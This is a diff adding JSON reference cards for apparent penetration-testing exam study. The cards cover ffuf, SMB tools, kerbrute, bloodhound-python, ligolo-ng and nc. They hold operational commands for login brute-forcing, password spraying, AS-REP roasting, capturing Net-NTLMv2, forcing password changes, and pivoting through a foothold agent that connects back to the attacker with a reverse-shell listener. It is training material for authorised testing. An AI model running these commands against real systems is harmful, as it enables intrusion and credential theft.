+    "cmd": "ffuf -request login.req -request-proto http -w /usr/share/seclists/Passwords/Common-Credentials/500-worst-passwords.txt:PASS -fr 'Invalid'",
+    "explanation": "A login from a Burp request file"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "curl -s -H 'Host: does-not-exist.<DOMAIN>' http://$IP | wc -c",
+    "explanation": "The wildcard baseline size before vhost fuzzing"
+   },
+   {
+    "cmd": "gobuster dir -u http://$IP:8080 -w /usr/share/wordlists/dirb/common.txt --proxy http://$IP:3128",
+    "explanation": "Through a proxy"
+   },
+   {
+    "cmd": "ffuf -u 'http://$IP/index.php?FUZZ=1' -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -fs '<SIZE>'",
+    "explanation": "Parameter discovery"
+   },
+   {
+    "cmd": "gobuster dns -d '<DOMAIN>' -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt",
+    "explanation": "Subdomains by DNS"
+   },
+   {
+    "cmd": "wpscan --url http://$IP --enumerate p,u --plugins-detection aggressive",
+    "explanation": "WordPress plugins and users"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-smb",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "smbclient, rpcclient, enum4linux-ng",
+  "description": "The SMB trio for shares, null sessions and users without nxc.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "Usage: smbclient [OPTIONS] service <password>\n  -M, --message=HOST                           Send message\n  -I, --ip-address=IP                          Use this IP to connect to\n  -E, --stderr                                 Write messages to stderr\n                                               instead of stdout\n  -L, --list=HOST                              Get a list of shares available\n                                               on a host\n  -T, --tar=<c|x>IXFvgbNan                     Command line tar\n  -D, --directory=DIR                          Start from directory\n  -c, --command=STRING                         Execute semicolon separated\n                                               commands\n  -b, --send-buffer=BYTES                      Changes the transmit/send buffer\n  -t, --timeout=SECONDS                        Changes the per-operation\n                                               timeout\n  -p, --port=PORT                              Port to connect to\n  -g, --grepable                               Produce grepable output\n  -q, --quiet                                  Suppress help message\n  -B, --browse                                 Browse SMB servers using DNS\n\nHelp options:\n  -?, --help                                   Show this help message\n      --usage                                  Display brief usage message\n\nCommon Samba options:\n  -d, --debuglevel=DEBUGLEVEL                  Set debug level\n      --debug-stdout                           Send debug output to standard\n                                               output\n  -s, --configfile=CONFIGFILE                  Use alternative configuration\n                                               file\n      --option=name=value                      Set smb.conf option from\n                                               command line\n  -l, --log-basename=LOGFILEBASE               Basename for log/debug files\n      --leak-report                            enable talloc leak reporting on\n                                               exit\n      --leak-report-full                       enable full talloc leak\n                                               reporting on exit\n\nConnection options:\n  -R, --name-resolve=NAME-RESOLVE-ORDER        Use these name resolution\n                                               services only\n  -O, --socket-options=SOCKETOPTIONS           socket options to use\n  -m, --max-protocol=MAXPROTOCOL               Set max protocol level\n  -n, --netbiosname=NETBIOSNAME                Primary netbios name\n      --netbios-scope=SCOPE                    Use this Netbios scope\n  -W, --workgroup=WORKGROUP                    Set the workgroup name\n      --realm=REALM                            Set the realm name\n\nCredential options:\n  -U, --user=[DOMAIN/]USERNAME[%PASSWORD]      Set the network username\n  -N, --no-pass                                Don't ask for a password\n      --password=STRING                        Password\n      --pw-nt-hash                             The supplied password is the NT\n                                               hash\n  -A, --authentication-file=FILE               Get the credentials from a file\n  -P, --machine-pass                           Use stored machine account\n                                               password\n      --simple-bind-dn=DN                      DN to use for a simple bind\n      --use-kerberos=desired|required|off      Use Kerberos authentication\n      --use-krb5-ccache=CCACHE                 Credentials cache location for\n                                               Kerberos\n      --use-winbind-ccache                     Use the winbind ccache for\n                                               authentication\n      --client-protection=sign|encrypt|off     Configure used protection for\n                                               client connections\n\nDeprecated legacy options:\n  -k, --kerberos                               DEPRECATED: Migrate to\n                                               --use-kerberos\n\nVersion options:",
+  "commands": [
+   {
+    "cmd": "smbclient -L //$IP/ -N",
+    "explanation": "List shares anonymously"
+   },
+   {
+    "cmd": "smbclient //$IP/'<SHARE>' -U '<USER>%<PASS>' -c 'recurse ON; prompt OFF; mget *'",
+    "explanation": "Pull a share down whole"
+   },
+   {
+    "cmd": "rpcclient -U '' -N $IP -c 'enumdomusers; querydispinfo; getdompwinfo'",
+    "explanation": "Null session users, descriptions, password policy"
+   },
+   {
+    "cmd": "enum4linux-ng -A $IP",
+    "explanation": "Everything the null session gives, in one report"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "smbclient //$IP/'<SHARE>' -U '<USER>' --pw-nt-hash '<NTHASH>'",
+    "explanation": "A share with a hash"
+   },
+   {
+    "cmd": "smbmap -H $IP -u '<USER>' -p '<PASS>' -R",
+    "explanation": "Recursive listing with permissions"
+   },
+   {
+    "cmd": "rpcclient -U '<USER>%<PASS>' $IP -c 'queryuser 0x1f4'",
+    "explanation": "One account by RID: 500 is Administrator"
+   },
+   {
+    "cmd": "sudo impacket-smbserver share . -smb2support",
+    "explanation": "Serve a directory to the target, and catch Net-NTLMv2"
+   },
+   {
+    "cmd": "net rpc password '<TARGET_USER>' '<NEWPASS>' -U '<DOMAIN>'/'<USER>'%'<PASS>' -S $DC_IP",
+    "explanation": "ForceChangePassword from Kali"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-ldap-bh",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "ldapsearch, bloodhound-python, kerbrute",
+  "description": "Domain enumeration from Kali. ldapsearch for a quick look, bloodhound-python for the graph, kerbrute for usernames with no lockout.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "usage: bloodhound-python [-h] [-c COLLECTIONMETHOD] [-d DOMAIN] [-v]\n                         [-u USERNAME] [-p PASSWORD] [-k] [--hashes HASHES]\n                         [-no-pass] [-aesKey hex key]\n                         [--auth-method {auto,ntlm,kerberos}] [-ns NAMESERVER]\n                         [--dns-tcp] [--dns-timeout DNS_TIMEOUT] [-dc HOST]\n                         [-gc HOST] [-w WORKERS] [--exclude-dcs]\n                         [--disable-pooling] [--disable-autogc] [--zip]\n                         [--computerfile COMPUTERFILE] [--cachefile CACHEFILE]\n                         [--ldap-channel-binding] [--use-ldaps]\n                         [-op PREFIX_NAME]\n\nPython based ingestor for BloodHound LEGACY\nFor help or reporting issues, visit https://github.com/dirkjanm/BloodHound.py\n\noptions:\n  -h, --help            show this help message and exit\n  -c, --collectionmethod COLLECTIONMETHOD\n                        Which information to collect. Supported: Group,\n                        LocalAdmin, Session, Trusts, Default (all previous),\n                        DCOnly (no computer connections), DCOM, RDP,PSRemote,\n                        LoggedOn, Container, ObjectProps, ACL, All (all except\n                        LoggedOn). You can specify more than one by separating\n                        them with a comma. (default: Default)\n  -d, --domain DOMAIN   Domain to query.\n  -v                    Enable verbose output\n\nauthentication options:\n  Specify one or more authentication options.\n  By default Kerberos authentication is used and NTLM is used as fallback.\n  Kerberos tickets are automatically requested if a password or hashes are specified.\n\n  -u, --username USERNAME\n                        Username. Format: username[@domain]; If the domain is\n                        unspecified, the current domain is used.\n  -p, --password PASSWORD\n                        Password\n  -k, --kerberos        Use kerberos ccache file\n  --hashes HASHES       LM:NLTM hashes\n  -no-pass              don't ask for password (useful for -k)\n  -aesKey hex key       AES key to use for Kerberos Authentication (128 or 256\n                        bits)\n  --auth-method {auto,ntlm,kerberos}\n                        Authentication methods. Force Kerberos or NTLM only or\n                        use auto for Kerberos with NTLM fallback\n\ncollection options:\n  -ns, --nameserver NAMESERVER\n                        Alternative name server to use for queries\n  --dns-tcp             Use TCP instead of UDP for DNS queries\n  --dns-timeout DNS_TIMEOUT\n                        DNS query timeout in seconds (default: 3)\n  -dc, --domain-controller HOST\n                        Override which DC to query (hostname)\n  -gc, --global-catalog HOST\n                        Override which GC to query (hostname)\n  -w, --workers WORKERS\n                        Number of workers for computer enumeration (default:\n                        10)\n  --exclude-dcs         Skip DCs during computer enumeration\n  --disable-pooling     Don't use subprocesses for ACL parsing (only for\n                        debugging purposes)\n  --disable-autogc      Don't automatically select a Global Catalog (use only\n                        if it gives errors)\n  --zip                 Compress the JSON output files into a zip archive\n  --computerfile COMPUTERFILE\n                        File containing computer FQDNs to use as allowlist for\n                        any computer based methods\n  --cachefile CACHEFILE\n                        Cache file (experimental)\n  --ldap-channel-binding",
+  "commands": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -s base namingcontexts",
+    "explanation": "Does it bind anonymously, and what is the base DN"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -b 'DC=corp,DC=local' '(objectClass=user)' sAMAccountName description",
+    "explanation": "Users and their descriptions"
+   },
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "explanation": "Collect everything; Mark as Owned, Shortest Path from Owned"
+   },
+   {
+    "cmd": "kerbrute userenum -d '<DOMAIN>' --dc $DC_IP users.txt",
+    "explanation": "Valid usernames, no lockout"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip --dns-tcp",
+    "explanation": "Through a tunnel, when UDP DNS does not pass"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D '<DOMAIN>\\<USER>' -w '<PASS>' -b 'DC=corp,DC=local' '(servicePrincipalName=*)' sAMAccountName",
+    "explanation": "Roastable accounts by hand"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u users.txt -p '' --asreproast asrep.txt",
+    "explanation": "AS-REP roast a user list without a credential"
+   },
+   {
+    "cmd": "kerbrute passwordspray -d '<DOMAIN>' --dc $DC_IP users.txt '<PASS>'",
+    "explanation": "One password across every user, Kerberos pre-auth so it is fast"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-ligolo",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "ligolo-ng",
+  "description": "The pivot of choice in the mentor sessions. A tun interface on Kali, an agent on the foothold, a route to the internal subnet, and every tool works unchanged.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "Ligolo-ng dev / none / unknown\nMade in France with love by @Nicocha30!\nhttps://github.com/nicocha30/ligolo-ng\n\nUsage of ligolo-proxy:\n  -allow-domains string\n        autocert authorised domains, if empty, allow all domains, multiple domains should be comma-separated.\n  -api-laddr string\n        API server listening address (default: 127.0.0.1:8080)\n  -autocert\n        automatically request letsencrypt certificates, requires port 80 to be accessible\n  -certfile string\n        TLS server certificate (default \"certs/cert.pem\")\n  -config string\n        the config file to use\n  -cpuprofile file\n        write cpu profile to file\n  -daemon\n        run as daemon mode (no CLI)\n  -history string\n        readline history file\n  -keyfile string\n        TLS server key (default \"certs/key.pem\")\n  -laddr string\n        listening address (prefix with http(s):// for websocket) (default \"0.0.0.0:11601\")\n  -max-inflight int\n        maximum number of in-flight TCP connection requests per tunnel (default 4096)\n  -memprofile file\n        write memory profile to file\n  -nobanner\n        don't show banner on startup\n  -selfcert\n        dynamically generate self-signed certificates\n  -selfcert-cache string\n        directory used to cache self-signed certificates\n  -selfcert-domain string\n        The selfcert TLS domain to use (default \"ligolo\")\n  -v    enable verbose mode\n  -version\n        show the current version",
+  "commands": [
+   {
+    "cmd": "sudo ip tuntap add user $USER mode tun ligolo && sudo ip link set ligolo up",
+    "explanation": "Once per session: the interface"
+   },
+   {
+    "cmd": "ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
+    "explanation": "The proxy on Kali; then in it: session, start"
+   },
+   {
+    "cmd": "ligolo-agent -connect '<KALI_IP>':11601 -ignore-cert",
+    "explanation": "On the foothold (agent.exe on Windows). Then in the proxy: session, start"
+   },
+   {
+    "cmd": "sudo ip route add '<SUBNET>'/24 dev ligolo",
+    "explanation": "Route the internal subnet through the tunnel; now nmap and nxc reach it directly"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444",
+    "explanation": "In the proxy: a reverse-shell listener on the pivot that forwards back to Kali"
+   },
+   {
+    "cmd": "sudo ip route add 240.0.0.1/32 dev ligolo",
+    "explanation": "The agent's own localhost through the tunnel"
+   },
+   {
+    "cmd": "ssh -D 1080 '<USER>'@$IP && proxychains -q nmap -sT -Pn -p 445 '<INTERNAL_IP>'",
+    "explanation": "The SSH SOCKS fallback when ligolo is not an option"
+   },
+   {
+    "cmd": "ssh -L 8443:'<INTERNAL_IP>':443 '<USER>'@$IP",
+    "explanation": "One port forwarded locally"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-misc",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "nc, socat, curl, snmpwalk, mysql, psql",
+  "description": "The small tools that are on every card: listeners, banner grabs, HTTP by hand, SNMP walks, database clients.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "[v1.10-50.1]\nconnect to somewhere:    nc [-options] hostname port[s] [ports] ...\nlisten for inbound:    nc -l -p port [-options] [hostname] [port]\noptions:\n    -c shell commands    as `-e'; use /bin/sh to exec [dangerous!!]\n    -e filename        program to exec after connect [dangerous!!]\n    -b            allow broadcasts\n    -g gateway        source-routing hop point[s], up to 8\n    -G num            source-routing pointer: 4, 8, 12, ...\n    -h            this cruft\n    -i secs            delay interval for lines sent, ports scanned\n        -k                      set keepalive option on socket\n    -l            listen mode, for inbound connects\n    -n            numeric-only IP addresses, no DNS\n    -o file            hex dump of traffic\n    -p port            local port number\n    -r            randomize local and remote ports\n    -q secs            quit after EOF on stdin and delay of secs\n    -s addr            local source address\n    -T tos            set Type Of Service\n    -t            answer TELNET negotiation\n    -u            UDP mode\n    -v            verbose [use twice to be more verbose]\n    -w secs            timeout for connects and final net reads\n    -C            Send CRLF as line-ending\n    -z            zero-I/O mode [used for scanning]\nport numbers can be individual or ranges: lo-hi [inclusive];\nhyphens in port names must be backslash escaped (e.g. 'ftp\\-data').",
+  "commands": [
+   {
+    "cmd": "nc -lvnp 443",
+    "explanation": "The listener, before the payload - sudo for ports under 1024"
+   },
+   {
+    "cmd": "echo '' | nc -nvC $IP '<PORT>'",
+    "explanation": "Banner from an unknown port"
+   },
+   {
+    "cmd": "curl -sk -D - -o /dev/null http://$IP/",
+    "explanation": "Headers only: server, redirects, cookies"
+   },
+   {
+    "cmd": "snmpwalk -v2c -c public $IP",
+    "explanation": "Walk everything; then the user, process and software OIDs"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "socat file:`tty`,raw,echo=0 tcp-listen:443",
+    "explanation": "A full tty listener; pair with socat exec on the target"
+   },
+   {
+    "cmd": "curl -s -x http://$IP:3128 http://127.0.0.1/",
+    "explanation": "Through an open proxy to the target's loopback"
+   },
+   {
+    "cmd": "mysql --skip-ssl -h $IP -u root",
+    "explanation": "MySQL, the client flag this Kali needs"
+   },
+   {
+    "cmd": "psql -h $IP -U postgres -d postgres",
+    "explanation": "PostgreSQL; postgres:postgres first"
+   },
+   {
+    "cmd": "snmpbulkwalk -v2c -c public $IP . > snmp.txt && grep -iE 'pass|user' snmp.txt",
+    "explanation": "Dump the whole tree and grep it"
+   },
+   {
+    "cmd": "curl -s http://$IP/.git/HEAD",
+    "explanation": "Exposed git repository"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
  },
  {
   "id": "v3-ref-hashformats",
